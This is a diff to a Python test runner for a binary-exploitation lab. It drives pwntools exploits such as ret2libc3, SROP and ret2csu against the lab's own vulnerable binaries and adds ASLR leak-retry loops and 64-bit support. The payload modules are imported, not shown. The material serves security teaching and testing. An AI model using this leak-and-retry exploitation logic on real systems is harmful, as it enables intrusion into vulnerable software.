@@ -20,18 +20,47 @@ sys.path.insert(0, str(LAB_ROOT / "src"))
 sys.path.insert(0, str(LAB_ROOT / "src" / "basic"))
 sys.path.insert(0, str(LAB_ROOT / "src" / "advanced"))
 
-from pwn import ELF, context, process, u32  # noqa: E402
+from pwn import ELF, context, process, u32, u64  # noqa: E402
 
 from common import targets  # noqa: E402
 
 TIMEOUT = 8.0
 
 
+def _needs_loader(path) -> bool:
+    """True for dynamic ELFs; static binaries must run directly."""
+    from elftools.elf.elffile import ELFFile
+
+    try:
+        with open(path, "rb") as f:
+            elf = ELFFile(f)
+            return any(seg["p_type"] == "PT_INTERP" for seg in elf.iter_segments())
+    except Exception:
+        return False
+
+
 def _spawn(name: str):
     binary = targets.binary(name)
-    loader = os.environ.get("LAB2_LOADER")
+    loader = os.environ.get("LAB2_LOADER") if _needs_loader(binary) else None
     if loader:
         libdir = os.environ.get("LAB2_LIBDIR", str(targets.BIN_DIR))
+        # ret2shellcode jumps into .bss and therefore needs the kernel's
+        # READ_IMPLIES_EXEC personality, which an external loader would drop.
+        if name == "ret2shellcode":
+            launcher = LAB_ROOT / "tools" / "exec_personality.py"
+            argv = [sys.executable, str(launcher), loader, libdir, str(binary)]
+        else:
+            argv = [loader, "--library-path", libdir, str(binary)]
+    else:
+        argv = [str(binary)]
+    return process(argv)
+
+
+def _spawn64(name: str):
+    binary = targets.binary(name)
+    loader = os.environ.get("LAB2_LOADER64") if _needs_loader(binary) else None
+    if loader:
+        libdir = os.environ.get("LAB2_LIBDIR64", str(targets.BIN_DIR / "amd64"))
         argv = [loader, "--library-path", libdir, str(binary)]
     else:
         argv = [str(binary)]
@@ -91,14 +120,29 @@ def run_ret2libc2() -> bool:
 
 def run_ret2libc3() -> bool:
     import ret2libc3 as exp
-    io = _spawn("ret2libc3")
-    io.recvuntil(exp.PROMPT, timeout=TIMEOUT)
-    io.sendline(exp.build_stage1())
-    leak = u32(io.recv(4, timeout=TIMEOUT))
-    base = exp.libc_base_from_leak(leak)
-    io.sendline(exp.build_stage2(base))
-    time.sleep(0.2)
-    return _check(io, b"PWNED_ret2libc3")
+    # puts() stops at NUL, so a leak can be short; validate the base and retry
+    # with a fresh ASLR draw when it is not page aligned.
+    for _ in range(5):
+        io = _spawn("ret2libc3")
+        try:
+            io.recvuntil(exp.PROMPT, timeout=TIMEOUT)
+            io.sendline(exp.build_stage1())
+            data = io.recvuntil(b"\n", timeout=TIMEOUT)
+            if not data:
+                raise ValueError("empty leak")
+            base = exp.libc_base_from_leak(u32(data[:4]))
+            io.sendline(exp.build_stage2(base))
+            time.sleep(0.2)
+            if _check(io, b"PWNED_ret2libc3"):
+                return True
+        except Exception:
+            pass
+        finally:
+            try:
+                io.close()
+            except Exception:
+                pass
+    return False
 
 
 def run_ret2dlresolve() -> bool:
@@ -119,6 +163,43 @@ def run_ret2dlresolve_manual() -> bool:
     return _check(io, b"PWNED_ret2dlresolve_manual")
 
 
+def run_srop() -> bool:
+    import srop as exp
+    io = _spawn("ret2syscall")
+    io.sendline(exp.build_payload())
+    time.sleep(0.2)
+    return _check(io, b"PWNED_srop")
+
+
+def run_ret2csu() -> bool:
+    import sys as _sys
+
+    _sys.path.insert(0, str(LAB_ROOT / "src" / "advanced"))
+    import ret2csu as exp
+    for _ in range(5):
+        io = _spawn64("ret2csu")
+        try:
+            io.send(exp.build_stage1())
+            io.recvuntil(b"bye~\n", timeout=TIMEOUT)
+            raw = io.recvuntil(b"\n", timeout=TIMEOUT)
+            if not raw:
+                raise ValueError("empty leak")
+            leak = u64(raw[:-1].ljust(8, b"\x00"))
+            base = exp.libc_base_from_leak(leak)
+            io.send(exp.build_stage2(base))
+            time.sleep(0.3)
+            if _check(io, b"PWNED_ret2csu"):
+                return True
+        except Exception:
+            pass
+        finally:
+            try:
+                io.close()
+            except Exception:
+                pass
+    return False
+
+
 CASES = {
     "ret2text": run_ret2text,
     "ret2shellcode": run_ret2shellcode,
@@ -128,6 +209,8 @@ CASES = {
     "ret2libc3": run_ret2libc3,
     "ret2dlresolve": run_ret2dlresolve,
     "ret2dlresolve_manual": run_ret2dlresolve_manual,
+    "srop": run_srop,
+    "ret2csu": run_ret2csu,
 }
 
 
@@ -141,7 +224,9 @@ def main(argv: list[str]) -> int:
         try:
             ok = CASES[name]()
         except Exception as exc:  # noqa: BLE001
-            print(f"ERROR: {exc}")
+            import traceback
+            traceback.print_exc()
+            print(f"ERROR: {exc!r}")
             ok = False
         results[name] = ok
         print("PASS" if ok else "FAIL")
